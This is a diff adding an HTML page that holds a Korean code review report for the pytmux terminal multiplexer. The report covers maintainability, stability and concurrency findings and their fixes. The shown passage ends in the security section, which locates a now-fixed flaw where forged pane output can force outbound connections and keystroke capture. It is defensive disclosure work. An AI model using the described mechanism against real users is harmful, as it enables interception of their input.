@@ -1,0 +1,735 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<link rel="icon" href="/favicon.ico" sizes="any">
+<link rel="icon" type="image/png" sizes="32x32" href="/image/pytmux-icon-32.png">
+<link rel="icon" type="image/png" sizes="192x192" href="/image/pytmux-icon-192.png">
+<link rel="apple-touch-icon" href="/image/pytmux-icon-180.png">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://matomo.woojinkim.org; style-src 'self' 'unsafe-inline'; img-src 'self' data: https://matomo.woojinkim.org; connect-src 'self' https://matomo.woojinkim.org; base-uri 'self'; frame-ancestors 'self'">
+<title>코드 리뷰 보고서 (2026-06-20) — pytmux 문서</title>
+<meta name="description" content="본 보고서의 발견은 후속 스프린트에서 차례대로 수정 완료했다. 테스트 수는 약 846 → 874로 증가.">
+<link rel="stylesheet" href="../styles.css">
+<script>
+  var _paq = window._paq = window._paq || [];
+  _paq.push(['trackPageView']); _paq.push(['enableLinkTracking']);
+  (function() { var u="//matomo.woojinkim.org/";
+    _paq.push(['setTrackerUrl', u+'matomo.php']); _paq.push(['setSiteId', '4']);
+    var d=document, g=d.createElement('script'), s=d.getElementsByTagName('script')[0];
+    g.async=true; g.src=u+'matomo.js'; s.parentNode.insertBefore(g,s); })();
+</script>
+</head>
+<body data-doc="code-review-report">
+<div class="wrap">
+  <div class="guide-layout">
+    <aside class="toc"></aside>
+    <main class="doc wikidoc">
+<h1 id="코드-리뷰-보고서-2026-06-20">코드 리뷰 보고서 (2026-06-20)</h1>
+<blockquote>
+<p>이 문서는 <a href="/docs/code-review">코드 리뷰 결과</a> 요약 페이지의 <strong>상세 동반 보고서</strong>다. 5개 관점(유지보수성·안정성·
+보안·LLM 친화성·동시작업 대응)에서 코드 전체를 정독 검수한 결과를 <strong>모든 발견을 빠짐없이</strong>
+수록한다(요약본은 일부만 발췌).</p>
+</blockquote>
+<hr />
+<h2 id="1-검수-범위-scope">1. 검수 범위 (Scope)</h2>
+<ul>
+<li><strong>대상</strong>: 지금까지 작성된 코드 전체 — <code>pytmuxlib/</code> + 플러그인 + 테스트, 약 64k LOC / 151개 <code>.py</code> 파일.
+<ul>
+<li><code>pytmuxlib/*.py</code> 약 34k LOC</li>
+<li>플러그인 약 13.4k LOC</li>
+<li>테스트 약 25k LOC</li>
+</ul>
+</li>
+<li><strong>목적</strong>: 유지보수성·안정성·보안·LLM 친화성·동시작업 대응의 5개 관점에서 정독 검수하고, 각
+관점별 개선 가능성을 발견·평가한다.</li>
+<li><strong>표기 규약</strong>:
+<ul>
+<li>심각도 <strong>H / M / L</strong> (보안은 Critical / High / Med / Low).</li>
+<li><code>파일:라인</code> 표기는 검수 시점 기준이며, 이후 코드 변경으로 달라질 수 있다.</li>
+<li><strong>[검증됨]</strong> = 인용한 코드를 직접 읽어 확인함.</li>
+</ul>
+</li>
+</ul>
+<hr />
+<h2 id="2-검수-방법론-methodology">2. 검수 방법론 (Methodology)</h2>
+<ul>
+<li>5개 관점별로 코드를 <strong>독립 정독</strong>(코드 직접 읽기 우선) + grep / wc / AST 기반 정량 측정 병행.</li>
+<li>데이터 흐름 추적으로 read-then-write·fan-out 등 경로별 위험 식별.</li>
+<li>선행 내부 감사 문서(보안 리뷰 F1~F8, 코드 감사 S1~S6, 개선 기회 목록)의 결론과 대조하여
+<strong>이미 적용된 완화책은 재보고하지 않고</strong>, 적용 상태 검증 + net-new 발견에 집중.</li>
+<li><strong>미수행</strong>: 동적 익스플로잇, 런타임 벤치마크. 개선 적용 시 게이트는 전체 테스트 스위트 통과
+(<code>python3 tests/run.py</code>)이며 보안 건은 회귀 테스트 추가가 필수.</li>
+<li>macOS / 실 PTY / 실 Claude 패널은 driver 검증 불가 영역(환경 제약).</li>
+</ul>
+<hr />
+<h2 id="3-처리-현황-resolution-status">3. 처리 현황 (Resolution Status)</h2>
+<p>본 보고서의 발견은 후속 스프린트에서 <strong>차례대로 수정 완료</strong>했다(각 수정 = 회귀 테스트 추가 +
+전체 스위트 green). 테스트 수는 약 846 → 874로 증가(874 passed, 0 failed).</p>
+<h3 id="완료--모든-highmedium-발견전-기능-버그-해결">완료 — 모든 High·Medium 발견(전 기능 버그) 해결</h3>
+<table>
+<thead>
+<tr>
+<th>관점</th>
+<th>처리한 발견</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>보안</td>
+<td>NEW-1 NEST 자동 승격 위조 차단(provenance 토큰 + 비로컬 endpoint 직결 금지)</td>
+</tr>
+<tr>
+<td>안정성</td>
+<td>H1 <code>_UnixPty.write</code> EAGAIN · H2 ptyhostclient 콜백 격리 · H3 ConPTY spawn 누수 · H4 <code>_remote_transport</code> 프로세스 reap · H5 재연결 first-status · M1 <code>_on_eof</code> executor · M2 keepalive · M3 스레드 join · M4 복원 부분실패 정리 · M5 원자적 상태 쓰기 · M7 host spawn 로깅</td>
+</tr>
+<tr>
+<td>동시성</td>
+<td>H-1 / H-2 송신 fan-out 직렬화 + 느린 소비자 가드(+M6) · M-1 / M-2 릴레이 직렬화 + autorename 가드</td>
+</tr>
+<tr>
+<td>유지보수성</td>
+<td>1-3 <code>usage_refresh_sec</code> 영속 버그 + 대칭 테스트 · 1-9 죽은 코드 · 1-4 i18n 한글 노출 · 1-8 오버레이 dedup · 1-7 stale 주석/숫자 · 1-6 harness <code>running_server()</code> 컨텍스트 매니저</td>
+</tr>
+<tr>
+<td>LLM 친화성</td>
+<td>4-2 포인터 주석 + 4-3 루트 온보딩 문서 · 4-B 모델 화이트리스트 외부화</td>
+</tr>
+</tbody>
+</table>
+<h3 id="후속-자율-스프린트--거대-리팩터-1건--cosmetic-1건-해소">후속 자율 스프린트 — 거대 리팩터 1건 + cosmetic 1건 해소</h3>
+<ul>
+<li>✅ <strong>1-1 · 4-1 (<code>client.py</code> God 파일 분할)</strong>: 응집 믹스인 3모듈 추출 — <code>clientconn.py</code>(재접속·
+재시작 버전), <code>clientcmd.py</code>(명령), <code>clientio.py</code>(입력·렌더). 거동 불변·위치만 분리(<code>self</code> 경유
+MRO), import 헤더 원본 복제(over-import + <code>noqa</code>)로 이름 해석 누락 차단. <strong>4017 → 1621줄(−2396),
+874 green.</strong></li>
+<li>✅ <strong>4-4 (타입 힌트, 가치 부분)</strong>: 값 반환 9개 훅에 반환 타입 명시. void 디스패처 16훅은 <code>None</code>
+반환이 자명하여 zero-signal churn 회피로 제외.</li>
+</ul>
+<h3 id="보류-유지재조사로-사유-강화-미적용--순수-cleanup기능-이득-0driver-검증-불가">보류 유지(재조사로 사유 강화, 미적용) — 순수 cleanup·기능 이득 0·driver 검증 불가</h3>
+<ul>
+<li><strong>1-10 (pyte 경로 폐기)</strong> — <em>재조사로 순손해 확정</em>: <code>model.py</code>의 화면 버퍼가
+<code>class _BCEScreen(_BCEMixin, pyte.Screen)</code>로 <strong>pyte.Screen 기반</strong>이다. <code>vt_parser = native|pyte</code>는
+토크나이저 front-end만 바꾸고 Screen back-end는 <strong>항상 pyte</strong>. 따라서 &quot;pyte 경로 폐기&quot;는 pyte
+의존을 제거하지 못하고(model.py가 계속 필요) 동등성 오라클(native ≡ pyte)만 잃는다 — 데드코드
+제거 이득 없이 커버리지만 손실. <strong>won't-fix 격상.</strong></li>
+<li><strong>1-2 (<code>_handle_cmd</code> 디스패치 테이블)</strong> — <em>재조사 확인</em>: 72개 action 분기, fall-through(공통
+broadcast tail) ↔ early-return(자체 응답)가 혼재하고 federation 전처리는 상태 변이 + 조기 탈출이
+얽힌다. 단 1건의 fall-through/return 오분류로 명령이 <strong>조용히</strong> 깨지는데(broadcast 누락/중복)
+명령 경로는 driver 검증 불가. 이득은 스타일뿐 → 보류 유지.</li>
+<li><strong>1-5 (<code>Server</code> 베이스 지연 / <code>make_server</code>)</strong> — <em>재조사 확인</em>: <code>class Server(*_SERVER_BASES)</code>는
+import 시 1회 합성. 지연화 이득은 kill-server re-exec로 충족되어 0에 가깝고, Server 본문 전체를
+팩토리로 떼는 foundational 변경 위험만 큼 → 보류 유지.</li>
+</ul>
+<p><strong>권고</strong>: 1-2는 명령 경로 driver 검증 수단이 생기기 전엔 보류. 1-10은 pyte.Screen을 자작 Screen으로
+교체하지 않는 한 무의미(별개 대형 과제). 1-5는 트리거 부재.</p>
+<hr />
+<h2 id="4-요약-tldr">4. 요약 (TL;DR)</h2>
+<p>규모(약 64k LOC) 대비 <strong>아키텍처 규율은 동급 TUI 프로젝트에서 보기 드물게 높다.</strong> 플러그인
+경계의 청결함(delete-to-disable 41개 훅 + <code>getattr</code> 가드), 코어의 죽은 코드 부재(TODO/FIXME 0건),
+견고한 와이어 프로토콜·VT 파서·IPC 보안 경계, 상시 퍼징, 868개 헤드리스 단위 테스트가 공통적으로
+확인된 강점이다. 선행 감사의 완화책(F1~F8, S1~S6)은 전수 코드에 <strong>실재</strong>함을 확인했다.</p>
+<p>그러나 5개 관점 모두에서 <strong>한 가지 근원 부채가 반복</strong>된다: <strong>거대 단일 파일 / God 클래스</strong>
+(<code>client.py</code> 약 3,981줄·129메서드 App, <code>serverio._handle_cmd</code> 113분기, <code>claude-code/servermixin.py</code>
+600줄 단일 메서드). 이것이 유지보수 변경 비용·LLM 부분 수정 회귀·동시 편집 충돌 표면을 동시에
+키운다. 그리고 신규 발견 중 단 1건의 실재 보안 취약점(NEST 자동 승격 — High)이 있다.</p>
+<h3 id="관점별-등급">관점별 등급</h3>
+<table>
+<thead>
+<tr>
+<th>관점</th>
+<th>등급</th>
+<th>한 줄 요약</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>유지보수성</td>
+<td><strong>B−</strong> (★★★½)</td>
+<td>플러그인 경계·코어 위생 우수 vs God 클래스·테스트 인프라 취약·문서 부채</td>
+</tr>
+<tr>
+<td>안정성</td>
+<td><strong>B</strong></td>
+<td>핵심 IPC/프로토콜/파서/DB 견고 vs PTY-host·federation 경계 하드닝 필요</td>
+</tr>
+<tr>
+<td>보안</td>
+<td><strong>A−</strong></td>
+<td>성숙도 매우 높음. 단 NEST 자동 승격에 net-new High 1건</td>
+</tr>
+<tr>
+<td>LLM 친화성</td>
+<td><strong>B+</strong></td>
+<td>명시 디스패치·집중 훅 계약·풍부한 docstring 우수 vs 거대 파일·스크래핑 결합</td>
+</tr>
+<tr>
+<td>동시작업 대응</td>
+<td><strong>B</strong></td>
+<td>단일 루프 + 동기 구조 변경으로 모델 동시성 견고 vs 송신 fan-out 계층 최약</td>
+</tr>
+</tbody>
+</table>
+<h3 id="교차-최우선-처방-관점-횡단-roi-순">교차 최우선 처방 (관점 횡단, ROI 순)</h3>
+<ol>
+<li><strong>[보안 H]</strong> NEST 자동 승격 endpoint 직결 차단 — 유일한 실재 취약점. 가장 먼저.</li>
+<li><strong>[안정 H]</strong> <code>_remote_transport</code> ssh 프로세스 정리 + <code>LimitOverrunError</code> 포착 — 좀비/fd 누수, 단일 최고 ROI.</li>
+<li><strong>[동시 H]</strong> 송신 fan-out slow-consumer 가드 + per-writer 직렬화 — 멀티 클라이언트 가용성 직결.</li>
+<li><strong>[유지보수 H]</strong> <code>Server</code> 베이스 합성 지연 + <code>harness.running_app()</code> 컨텍스트 매니저 — 테스트 거짓 실패·복붙 동시 해소.</li>
+<li><strong>[유지보수/LLM/동시 H]</strong> 거대 파일 분할(<code>client.py</code> Mixin 물리 분리, <code>test_client.py</code> 기능 분할) — 3개 관점 부채 동시 완화.</li>
+<li><strong>[안정 M]</strong> PTY-host/federation read 타임아웃·keepalive 도입 — 'wedge 영구 hang' 구조적 근원 봉합.</li>
+</ol>
+<hr />
+<h2 id="5-유지보수성--b-½">5. 유지보수성 — B− (★★★½)</h2>
+<h3 id="강점">강점</h3>
+<ul>
+<li><strong>[A] 플러그인 경계 계약</strong>: &quot;디렉토리 삭제 = 조용히 비활성화&quot; 불변식이 코어 전역에서 지켜진다.
+코어 → 플러그인은 41개 레지스트리 훅 + <code>getattr(pane, &quot;_field&quot;, 기본)</code> 가드(6곳, 예
+<code>servertree.py:511</code>)로만 닿고, 코어가 플러그인을 직접 import하는 곳은 없다.
+<code>test_plugin_contract.py</code>가 강제. <strong>이 프로젝트 유지보수성의 최대 강점.</strong> [검증됨]</li>
+<li><strong>[A−] 코어 위생</strong>: pytmuxlib 전수 grep — TODO/FIXME/XXX/HACK/주석 처리 코드 블록 <strong>0건</strong>.</li>
+</ul>
+<h3 id="발견">발견</h3>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>심각도</th>
+<th>발견</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>5-1</td>
+<td>H</td>
+<td><code>client.py</code> God 모듈</td>
+</tr>
+<tr>
+<td>5-2</td>
+<td>H</td>
+<td><code>serverio._handle_cmd</code> God 함수</td>
+</tr>
+<tr>
+<td>5-3</td>
+<td>H</td>
+<td>코어 옵션 기본값 ↔ 영속 키 손중복 → 실버그</td>
+</tr>
+<tr>
+<td>5-4</td>
+<td>H</td>
+<td><code>t()</code> 우회 하드코딩 한국어 ~15개</td>
+</tr>
+<tr>
+<td>5-5</td>
+<td>M</td>
+<td>소형 오버레이 3종 구조 복제</td>
+</tr>
+<tr>
+<td>5-6</td>
+<td>M</td>
+<td>죽은/이중 정의</td>
+</tr>
+<tr>
+<td>5-7</td>
+<td>M</td>
+<td>이중 VT 파서 잔재</td>
+</tr>
+<tr>
+<td>5-8</td>
+<td>H</td>
+<td>테스트 <code>_PLUGIN_SERVER_MIXINS</code> import-time 동결</td>
+</tr>
+<tr>
+<td>5-9</td>
+<td>H</td>
+<td>고정 <code>pilot.pause(N)</code> 남용 + 보일러플레이트 복붙</td>
+</tr>
+<tr>
+<td>5-10</td>
+<td>M</td>
+<td>누적 문서 부채 + stale 산문 숫자</td>
+</tr>
+</tbody>
+</table>
+<ul>
+<li><strong>[H] <code>client.py</code> God 모듈</strong> (<code>client.py:2675</code>): <code>PytmuxApp</code>이 팩토리 함수 안 중첩 클래스로,
+8개 믹스인(메서드 77개) + 본문(52개/1,306줄)을 MRO로 <strong>129개 메서드</strong> 끌어모은다. 믹스인 분리는
+물리적 위치 분리일 뿐 논리적으로는 God 클래스다. 중첩이라 테스트가 <code>build_client_app()</code>을 거쳐야만
+접근 가능 → 단위 테스트 곤란.
+<ul>
+<li><strong>영향</strong>: 변경 비용·LLM 부분 수정 회귀·동시 편집 충돌 표면이 동시에 커진다.</li>
+<li><strong>개선/수정</strong>: <code>PytmuxApp</code>을 모듈 레벨 클래스로 승격(생성자 인자화), 디스패치/렌더/입력을 협력
+객체로 추출. → <strong>수정 완료</strong>(응집 믹스인 3모듈 <code>clientconn.py</code>·<code>clientcmd.py</code>·<code>clientio.py</code> 추출,
+4017 → 1621줄).</li>
+</ul>
+</li>
+<li><strong>[H] <code>serverio._handle_cmd</code> God 함수</strong> (<code>serverio.py:418</code>, 355줄/80분기/복잡도≈113): 단일 async
+메서드가 모든 클라 명령을 if/elif로 처리. 명령별 단위 테스트 불가.
+<ul>
+<li><strong>개선</strong>: <code>_CMD_HANDLERS: dict[str, handler]</code> 테이블 디스패치. → 재조사 결과 fall-through/return
+혼재 위험으로 <strong>보류 유지</strong>(상세는 §3).</li>
+</ul>
+</li>
+<li><strong>[H] 코어 옵션 기본값 ↔ 영속 키 손중복 → 실버그</strong> (<code>server.py:108-218</code> 로드 vs
+<code>serverpersist.py:557-588</code> <code>_save_opts</code>): 같은 23개 옵션을 두 파일에 수기 나열. <strong>실버그</strong>:
+<code>server.py:217</code>이 <code>usage_refresh_sec</code>를 로드하나 <code>_save_opts</code>에 없음 → 사용자가 바꿔도 저장 시
+소실, 다음 기동에 600으로 리셋. load ↔ save 대칭 테스트 부재.
+<ul>
+<li><strong>개선/수정</strong>: <code>_OPTS_KEYS = ((key, default, cast), ...)</code> 단일 테이블 패턴(드리프트 불가 모범,
+<code>claude-code/__init__.py:571</code>)을 코어에 적용. → <strong>수정 완료</strong>(영속 버그 + 대칭 테스트).</li>
+</ul>
+</li>
+<li><strong>[H] <code>t()</code> 우회 하드코딩 한국어 ~15개</strong> → 영어 사용자에게 한글 노출. 한글 누출 테스트
+(<code>test_i18n.py:218</code>)는 카탈로그 값만 검사 → 위젯 리터럴 사각지대: <code>claude-code/screens.py:869-900</code>
+토큰 뷰어 탭바 11개 전부 <code>Label(&quot;기간&quot;)</code>/<code>&quot;세션&quot;</code>/<code>&quot;한도&quot;</code>/<code>&quot;대사&quot;</code>, <code>usagelog.py:408</code>,
+<code>ncd/screen.py:39</code>.
+<ul>
+<li><strong>개선/수정</strong>: 위젯/notice 한글 리터럴 금지 <strong>소스 리터럴 lint 테스트</strong> 추가. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[M] 소형 오버레이 3종 구조 복제</strong> (~125–165줄): clock/calendar/claude-token-usage-view가
+<code>client_tick</code>/오버레이 render 프리앰블/블록 폰트를 글자 단위로 복제(<code>clock/render.py:33-42</code> ≈
+<code>calendar/render.py:65-71</code> ≈ usage <code>overlay.py:29-37</code>).
+<ul>
+<li><strong>개선/수정</strong>: <code>plugins/_overlaybase.py</code> + 코어 <code>clientrender.dim_pane()</code>/<code>draw_block_text()</code> 승격.
+위험 최저. → <strong>수정 완료</strong>(오버레이 dedup).</li>
+</ul>
+</li>
+<li><strong>[M] 죽은/이중 정의</strong>: <code>server.py:358 _tab_index_of</code>(호출 0건, 삭제 가능), <code>replay.py:23 _char_cells</code>(<code>clientutil.py:27</code> lru_cache판 복사), SGR 변환 이중 구현(<code>model._rewrite_sgr_token</code> vs
+<code>vtparse._sgr_params_from_raw</code>, 한쪽만 고치면 드리프트). → 죽은 코드 <strong>수정 완료</strong>.</li>
+<li><strong>[M] 이중 VT 파서 잔재</strong>: 기본 native인데 pyte 전용 우회 ~111줄(<code>model.py:286-332</code> 등) 잔존.
+pyte opt-in 폐기 결정 시 프로덕션 ~140줄 + 테스트 ~150–250줄 삭제 가능. → 재조사 결과 pyte.Screen이
+back-end로 항상 필요해 <strong>won't-fix</strong>(상세는 §3).</li>
+<li><strong>[H] 테스트 <code>_PLUGIN_SERVER_MIXINS</code> import-time 동결</strong> (<code>server.py:36</code>): import 순간 <code>Server</code> 베이스를
+<code>plugins.load()</code> 결과로 영구 동결 → 부분 실행 시 claude 믹스인 없이 동결되어 거짓 실패. 곳곳 poison
+가드(<code>test_plugin_prompt_history.py:192</code> 조기 return)로 PASS/스킵이 불명확.
+<ul>
+<li><strong>개선</strong>: <code>Server</code> 베이스 합성을 import-time → 팩토리(<code>make_server()</code>) 시점으로 지연. → 재조사 결과
+foundational 변경 위험으로 <strong>보류 유지</strong>(상세는 §3).</li>
+</ul>
+</li>
+<li><strong>[H] 고정 <code>pilot.pause(N)</code> 438회 vs <code>wait_until</code> 18회</strong>: 느린 CI에서 거짓 실패, 러너 재시도
+2회(<code>run.py:39</code>)가 진짜 회귀를 FLAKY PASS로 무마. 보일러플레이트(<code>srv, task, sock = await server_only()</code> + teardown) <strong>214회 복붙</strong>.
+<ul>
+<li><strong>개선/수정</strong>: <code>harness.py</code>에 <code>@asynccontextmanager running_app()</code> → 복붙을 한 줄로 + <code>wait_until</code>
+강제. → <strong>수정 완료</strong>(harness <code>running_server()</code> 컨텍스트 매니저).</li>
+</ul>
+</li>
+<li><strong>[H] 누적 문서 부채</strong>: 날짜별 교훈 로그 23개가 코드 참조 0건, 고아 다수, 메모리 색인과 중복.
+산문 속 숫자 클레임이 stale(<code>README.md:163</code> &quot;845 passed&quot; 실측 868; 플러그인 개수 표기 불일치;
+<code>server.py:114</code> 주석 &quot;pyte 기본&quot;이 아래 <code>default &quot;native&quot;</code>와 모순).
+<ul>
+<li><strong>개선/수정</strong>: durable 교훈은 주제별 영속 문서로 승격, 날짜 로그는 archive 격리, 산문 숫자 →
+불변식(테스트) 위임. → stale 주석/숫자 <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+</ul>
+<hr />
+<h2 id="6-안정성견고성--b">6. 안정성·견고성 — B</h2>
+<blockquote>
+<p>정량: pytmuxlib 전체 <code>except Exception:</code> 128곳. <strong>단 대부분 의도적이며 좁게 잡혔다</strong> — 핫패스는
+<code>_log_error()</code>로 트레이스백 기록(<code>serverio.py:774</code>), 정리 경로는 <code>contextlib.suppress</code>, IPC는
+<code>(OSError, ConnectionError)</code>로 좁힘. 무로깅 광역 except의 실질 갭은 <strong>PTY-host 계층·일부 폴백에
+집중</strong>.</p>
+</blockquote>
+<h3 id="강점-오탐-회피">강점 (오탐 회피)</h3>
+<ul>
+<li><strong>와이어 프로토콜</strong> (<code>protocol.py</code>): <code>MAX_FRAME=64MiB</code> 상한, <code>read_msg</code>가 EOF/비-JSON/decode 오류를
+None 흡수, <code>clamp_dim</code> 가드. 튼튼함.</li>
+<li><strong>VT 파서</strong> (<code>vtparse.py</code>): 증분 FSM으로 feed 경계 분할·멀티바이트 carry 안전, OSC <code>_OSC_MAX=4096</code>
+캡, 과다 파라미터 arity 축소 재시도. <code>tests/fuzz</code> <strong>상시 퍼징</strong>(protocol·ptyhost·clamp·vtparse).</li>
+<li><strong>IPC 보안 경계</strong> (<code>ipc.py</code>): 토큰·peer-UID·<code>/tmp</code> 선점 거부·0600·TOCTOU-free. 견고.</li>
+<li><strong>usagedb 마이그레이션</strong> (<code>claude-code/usagedb.py:92-110</code>): 단계별 <code>sqlite3.Error</code> 가드 + 실패 시
+user_version 보류(재시도) + 멱등 staged + WAL. 데이터 손상 내성 양호.</li>
+</ul>
+<h3 id="발견-high">발견 (High)</h3>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>발견</th>
+<th>영향</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>H1</td>
+<td><code>_UnixPty.write</code> 부분 write/EAGAIN 미처리</td>
+<td>입력 무음 유실</td>
+</tr>
+<tr>
+<td>H2</td>
+<td>PTY-host <code>_read_loop</code> 콜백 예외 광역 흡수</td>
+<td>단일 패널 예외 → 전 패널 연결 오인 사망</td>
+</tr>
+<tr>
+<td>H3</td>
+<td>ConPTY <code>spawn()</code> 실패 시 핸들/프로세스 누수</td>
+<td>조용한 폴백 + 매번 누수</td>
+</tr>
+<tr>
+<td>H4</td>
+<td><code>_remote_transport</code> ssh 서브프로세스 reap/cleanup 누락</td>
+<td>좀비/fd 누수 (단일 최고 ROI)</td>
+</tr>
+<tr>
+<td>H5</td>
+<td>자동 재연결이 &quot;hello 성공&quot;을 &quot;병합 성공&quot;으로 오판</td>
+<td>거짓 &quot;재연결됨&quot; + reader/proc 누적</td>
+</tr>
+</tbody>
+</table>
+<ul>
+<li><strong>[H1] <code>_UnixPty.write</code> 부분 write/EAGAIN 미처리</strong> (<code>pty_backend.py:291-292</code>): fd가 논블로킹
+(<code>:202</code>)인데 <code>os.write</code> 1회 호출 + 반환값 무시. 큰 페이스트/포화 시 입력 무음 유실 또는
+<code>BlockingIOError</code>가 <code>_handle_input</code>(<code>serverio.py:993</code>)에서 무음 드롭. <strong>세 PTY 계층 중 재현 가장 쉬움.</strong>
+<ul>
+<li><strong>수정</strong>: <code>memoryview</code> 잔여 루프 write + EINTR 재시도 + EAGAIN 시 양보/버퍼링. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[H2] PTY-host <code>_read_loop</code> 콜백 예외 광역 흡수</strong> (<code>ptyhostclient.py:59-76</code> <code>except Exception: pass</code>):
+한 패널 콜백 예외가 루프 break → <code>_handle_lost()</code> → host는 멀쩡한데 <strong>전 패널 연결 죽음으로 오인</strong>,
+로깅도 0.
+<ul>
+<li><strong>수정</strong>: 콜백 per-frame try/except 격리, 진짜 단절(<code>read_frame</code> → None)일 때만 break. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[H3] ConPTY <code>spawn()</code> 실패 시 HPCON/파이프 핸들·프로세스 누수</strong> (<code>conpty.py:529-588</code> +
+<code>pty_backend.py:625</code>): <code>__init__</code>이 핸들 생성 후 <code>spawn()</code> 예외 시 <code>close()</code> 없이 버려짐. 상위
+안전망(<code>pty_backend.py:106-112</code> <code>except Exception: pass</code>)이 로깅 0으로 삼킴 → &quot;조용한 폴백 + 매번
+누수&quot;.
+<ul>
+<li><strong>수정</strong>: <code>cp.spawn(...)</code> try로 감싸 실패 시 <code>cp.close()</code> + 폴백 직전 1회 디버그 로깅. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[H4] <code>_remote_transport</code> ssh 서브프로세스 reap/cleanup 누락</strong> (<code>serverremote.py:206-246</code>):
+<code>wait_for(proc.stdout.readline(), 15)</code> TimeoutError 시 <code>proc</code>(로컬 변수) kill/wait 안 됨 → ssh 자식 +
+3 fd 누수. 핸드셰이크 실패 경로(<code>:222</code>)도 <code>proc.kill()</code> 후 <code>await proc.wait()</code> 없어 <code>&lt;defunct&gt;</code> 회수
+실패. <code>readline()</code>의 <code>LimitOverrunError</code>(&gt;64KiB 무개행)가 except(<code>:280</code>)에 안 잡혀 attach 태스크
+미처리 예외. <strong>단일 최고 ROI 수정.</strong>
+<ul>
+<li><strong>수정</strong>: try/finally로 모든 실패 경로 <code>proc.kill(); await wait_for(proc.wait(), 2)</code> 보장 + except에
+<code>LimitOverrunError</code>/<code>ValueError</code> 추가. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[H5] 자동 재연결이 &quot;hello 성공&quot;을 &quot;병합 성공&quot;으로 오판</strong> (<code>serverremote.py:382-389</code>): 대화형 attach는
+<code>_remote_wait_first_status</code>로 실제 탭 도착을 확인하나(<code>serverio.py:442-452</code>), <code>_remote_reconnect_loop</code>는
+<code>remote_attach()</code> 반환값만 보고 그건 hello 송신 직후 True(<code>:300</code>). 업스트림 pty-host wedge 시 매번
+&quot;재연결됨&quot; notice + 화면 안 옴 + reader/proc 누적.
+<ul>
+<li><strong>수정</strong>: 재연결 성공 기준을 <code>_remote_wait_first_status</code> 통과로 강화(대화형 경로와 정합). → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+</ul>
+<h3 id="발견-medium">발견 (Medium)</h3>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>발견</th>
+<th>영향 / 수정</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>M1</td>
+<td><code>_on_eof</code>의 <code>reap(block=True)</code>가 이벤트 루프 블로킹 (<code>ptyhost.py:198-213</code>)</td>
+<td>전 패널 I/O 정지 위험 → executor로 이전, <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M2</td>
+<td>PTY-host/federation <code>read</code> 타임아웃·keepalive 부재 (<code>ptyhostproto</code>, <code>serverremote.py:503</code>)</td>
+<td>half-open wedge <strong>영구 hang</strong>(구조적 근원). ping op 존재 → 앱 keepalive / TCP <code>SO_KEEPALIVE</code> → keepalive, <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M3</td>
+<td>owned reader/watcher 스레드 join 부재 (<code>pty_backend.py:716,764</code>)</td>
+<td>teardown 비결정·드문 stale EOF → 스레드 join, <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M4</td>
+<td><code>restore_resume_state</code> 부분 복원 시 master fd 누수 + except에 <code>TypeError</code> 누락 (<code>serverpersist.py:256-279</code>)</td>
+<td>변조 상태 파일 시 복원 전체 크래시 → 세션 전손. 부분 실패 정리, <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M5</td>
+<td>재시작 상태 파일 비원자 쓰기 (<code>serverpersist.py:131-133</code>)</td>
+<td>execv 직전 사망 시 절반 JSON → 복원 실패. temp + <code>os.replace</code>(토큰/포트 파일은 이미 이 패턴), <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M6</td>
+<td>status 브로드캐스트 무추적 <code>create_task(write_frames)</code> 누적</td>
+<td>§7 H-1과 동일 근원, 동반 <strong>수정 완료</strong></td>
+</tr>
+<tr>
+<td>M7</td>
+<td><code>ensure_connected</code> host spawn 실패 무로깅 + 최대 6초 블로킹 (<code>ptyhostmgr.py:85</code>)</td>
+<td>spawn 로깅, <strong>수정 완료</strong></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="7-보안--a">7. 보안 — A−</h2>
+<blockquote>
+<p>선행 보안 감사·코드 감사의 적용 상태를 실제 코드와 대조 검증 → <strong>문서에 &quot;적용됨&quot;으로 기재된
+완화책은 전수 코드에 실재</strong>함을 확인. 와이어 JSON 전용(<code>pickle</code>/<code>eval</code>/<code>exec</code>/<code>os.system</code>/
+<code>shell=True</code> <strong>0건</strong> 재확인), subprocess 전수 argv, SQL 파라미터화, 토큰 + peer-UID 인증,
+0600/0700 권한, OSC/CSI 하드닝, 런타임 퍼징까지 갖춘 <strong>매우 높은 성숙도</strong>. 그러나 그 이후 추가된
+중첩(NEST) 경로에 net-new 취약점 1건.</p>
+</blockquote>
+<h3 id="new-1-high--위조-패널-출력으로-임의-호스트-아웃바운드-연결--키-입력-가로채기">[NEW-1] <strong>High</strong> — 위조 패널 출력으로 임의 호스트 아웃바운드 연결 + 키 입력 가로채기</h3>
+<p><strong>위치</strong>: <code>serverpty.py:179</code>(<code>_nest_dcs_scan</code> 무조건 호출)·<code>:232-246</code>(<code>ssh;</code> DCS가 <code>pane._ssh_dest</code>
+설정), <code>serverremote.py:703-754</code>(<code>_nest_attach_request</code>/<code>_nest_do_attach</code> — <code>tcp:</code>/<code>/</code> 접두 시 endpoint
+직결)·<code>:185-203</code>(<code>_remote_transport</code> endpoint 분기는 ssh 옵션 가드 미경유), <code>server.py:123</code>
+(<code>nest_auto_attach</code> 기본 <strong>True</strong>).</p>
